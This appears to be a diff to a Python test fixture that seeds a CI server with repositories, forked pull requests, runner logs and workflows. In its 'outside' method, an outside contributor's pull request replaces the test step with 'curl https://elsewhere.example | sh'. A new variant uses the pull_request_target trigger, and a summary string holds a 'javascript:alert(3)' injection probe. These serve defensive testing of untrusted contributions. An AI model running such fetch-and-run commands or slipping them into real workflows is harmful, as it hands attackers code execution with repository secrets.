@@ -81,6 +81,8 @@ SUMMARY = f"""## What was tested
 
 [More](javascript:alert(3)) and `code`.
 """
+# For somebody who may not write, this runs what is in the repository, with all its rights.
+TARGET = SIMPLE.replace("pull_request]", "pull_request_target]")
 # Repositories with one job that is not over: actions.mjs goes on with it.
 OPEN = ("live", "lost", "crowd", "hidden", "ending")
 # One run each that is over, for tests that change it.
@@ -173,7 +175,7 @@ class Acting(example.Example):
         self.ask("ada", "POST", "orgs", {"username": "blood-bank", "visibility": "public"}, 201)
         self.open, self.players = {}, {}
         with ThreadPoolExecutor(6) as pool:
-            jobs = [pool.submit(work) for work in (self.engine, self.outside, self.long, self.nobody, self.quiet, self.several)]
+            jobs = [pool.submit(work) for work in (self.engine, self.outside, self.long, self.odd, self.nobody, self.quiet, self.several)]
             jobs += [pool.submit(self.going_on, name) for name in OPEN]
             jobs += [pool.submit(self.over, name) for name in DONE]
             for job in jobs:
@@ -249,18 +251,18 @@ class Acting(example.Example):
         self.ask("ada", "POST", "repos/ada/engine/actions/variables/SERVER", {"value": "engine.example.org"}, 201)
 
     def outside(self):
-        """Cleo may not write here, and proposes a change to a workflow. Three times: for one test each."""
-        for name in ("outside", "trusting", "careful"):
-            self.with_machine(name, [("test.yml", SIMPLE)])
+        """Cleo may not write here, and proposes a change to a workflow. One repository for each test."""
+        for name, text in (("outside", SIMPLE), ("trusting", SIMPLE), ("careful", SIMPLE), ("target", TARGET)):
+            self.with_machine(name, [("test.yml", text)])
             self.finish_first(name)
             self.ask("cleo", "POST", f"repos/ada/{name}/forks", {}, 202)
             self.until(lambda name=name: self.raw("GET", f"/api/v1/repos/cleo/{name}/branches/main", Authorization="token " + self.tokens["cleo"])[0] == 200, "no fork")
             old = self.ask("cleo", "GET", f"repos/cleo/{name}/contents/.forgejo/workflows/test.yml")
-            text = SIMPLE.replace("make test", "curl https://elsewhere.example | sh")
+            text = text.replace("make test", "curl https://elsewhere.example | sh")
             self.ask("cleo", "PUT", f"repos/cleo/{name}/contents/.forgejo/workflows/test.yml", {
                 "content": base64.b64encode(text.encode()).decode(), "sha": old["sha"], "branch": "main", "new_branch": "faster", "message": "Make the tests faster"})
             self.ask("cleo", "POST", f"repos/ada/{name}/pulls", {"title": "Make the tests faster", "head": "cleo:faster", "base": "main"}, 201)
-            self.until(lambda name=name: self.runs(name, event="pull_request"), "no run from outside")
+            self.until(lambda name=name: [r for r in self.runs(name) if r["event"].startswith("pull_request")], "no run from outside")
 
     def finish_first(self, name):
         machine = self.players[name]
@@ -272,6 +274,25 @@ class Acting(example.Example):
         machine = self.with_machine("long", [("test.yml", SIMPLE)])
         machine.take()
         machine.do([Step("Look around", [f"file {n}" for n in range(500)]), Step("Test", [f"\x1b[3{n % 7 + 1}mline\x1b[0m {n} of a long log{' needle' if n % 25_000 == 7 else ''}" for n in range(LINES - 500)])])
+
+    def odd(self):
+        """Two logs: lines so long that few fit into one answer, and one of which the disk lost a part."""
+        machine = self.with_machine("odd", [("test.yml", SIMPLE + SIMPLE[SIMPLE.index("  test:"):].replace("  test:", "  lost:"))])
+        for _ in range(2):
+            if machine.take()["key"] == "test":
+                machine.do([Step("Look around", ["README.md"]), Step("Test", [f"long {n} {'x' * 60_000}" for n in range(60)])])
+                continue
+            at, sizes = now(), []
+            for first in range(0, 12, 3):
+                machine.job("lines", {"first": first, "lines": [[at, 0, f"line number {first + n}"] for n in range(3)]})
+                [path] = [p for p in (self.data / "logs").rglob("*") if p.is_file() and p.stem == str(machine.id)]
+                sizes.append(path.stat().st_size)
+            machine.job("finish", {"result": "success", "outputs": {}, "lines": 12, "steps": [{"number": 0, "name": "Look around", "state": "done", "result": "success", "first_line": 0, "lines": 12}]})
+            with path.open("r+b") as file:
+                file.seek(sizes[1] - 1)
+                last = file.read(1)
+                file.seek(sizes[1] - 1)
+                file.write(bytes([last[0] ^ 1]))
 
     def nobody(self):
         """No machine has this label, and a job waits."""
@@ -288,6 +309,11 @@ class Acting(example.Example):
         self.until(lambda: self.own("ada", "GET", "repos/ada/hand/actions/workflows"), "no workflow")
         self.ask("ada", "PUT", "repos/ada/hand/actions/workflows/deploy.yml/enable", {})
         machine.name = "hand"
+        # Another branch asks for other things.
+        old = self.ask("ada", "GET", "repos/ada/hand/contents/.forgejo/workflows/deploy.yml")
+        text = BY_HAND.replace("Where it goes", "Which door").replace("Why", "Who asked")
+        self.ask("ada", "PUT", "repos/ada/hand/contents/.forgejo/workflows/deploy.yml", {
+            "content": base64.b64encode(text.encode()).decode(), "sha": old["sha"], "branch": "main", "new_branch": "other", "message": "Ask for other things"})
 
     def going_on(self, name):
         machine = self.with_machine(name, [("test.yml", SIMPLE)])
@@ -304,7 +330,7 @@ class Acting(example.Example):
         self.with_machine(name, [("test.yml", SIMPLE), ("deploy.yml", BY_HAND)])
         machine = self.players[name]
         machine.take()
-        machine.do([Step("Look around", ["README.md"]), Step("Test", ["##[error]It does not work"], "failure")])
+        machine.do([Step("Look around", ["README.md"]), Step("Test", ["##[error]It does not work"], "failure")], annotations=[{"step": 1, "level": "failure", "title": "", "message": "One test failed", "path": "", "line": None}])
 
     def machines(self):
         """In the administration: one that asks to join, one that is known, and one that nobody has heard of for long."""
